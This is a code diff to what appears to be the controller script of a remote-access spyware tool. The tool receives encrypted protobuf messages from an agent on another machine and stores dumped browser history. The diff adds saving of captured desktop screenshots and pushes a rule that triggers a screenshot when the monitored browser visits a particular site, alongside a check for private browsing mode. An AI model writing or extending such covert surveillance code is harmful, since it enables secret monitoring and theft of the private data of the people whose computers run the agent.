@@ -277,6 +277,16 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                     with open(os.path.join(current_dir, outputt.BrowserName, outputt.UserProfile, "History Dumps", timee, "HistoryDump.sqlite"), "wb") as history_file:
                         history_file.write(outputt.HistoryFile)
                     print("History File Size: " + str(len(outputt.HistoryFile)))
+                elif Protobuftype == "ScreenShotOutput":
+                    outputt = Serialize_pb2.ScreenShotOutput()
+                    outputt.ParseFromString(outputb)
+                    if not os.path.exists(os.path.join(current_dir, "Screenshots")):
+                        os.mkdir(os.path.join(current_dir, "Screenshots"))
+                    timee = str(time.time())
+                    os.mkdir(os.path.join(current_dir, "ScreenShots", timee))
+                    with open(os.path.join(current_dir, "ScreenShots", timee, "screenshot.png"), "wb") as screenshot:
+                        screenshot.write(outputt.ScreenshotFile)
+                    
 
 def CommandTheAgent(conn, symmetricKey):
     t = threading.Thread(target = ReceiveCommandOutputOrProtoBufMessage, args = (conn, symmetricKey))
@@ -383,7 +393,7 @@ def main(oldKey):
                                         conn.send(ConvertToClientReadableMessage(encrypt(b'yes', symmetricKey)).decode().encode('utf-8'))
                                         link = base62.encodebytes(b'http://example.com/rules.xml')
                                         # + b'"' + link.encode('utf-8') + b'"'
-                                        conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.CurrentSite() == "BpvTv9A46Pl6Ent"]{Test.Print(The CurrentSite function is working)}</if><if>[Browser.IsPrivateMode()]{<every>[1]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
+                                        conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.CurrentSite() == "BpvTv9A46Pl6Ent"]{System.ScreenShotDesktop()}</if><if>[Browser.IsPrivateMode()]{<every>[1]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
                                         #conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.IsPrivateMode()]{<every>[1]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
                                     CommandTheAgent(conn, symmetricKey)
                                 elif msg1 == oldKey:
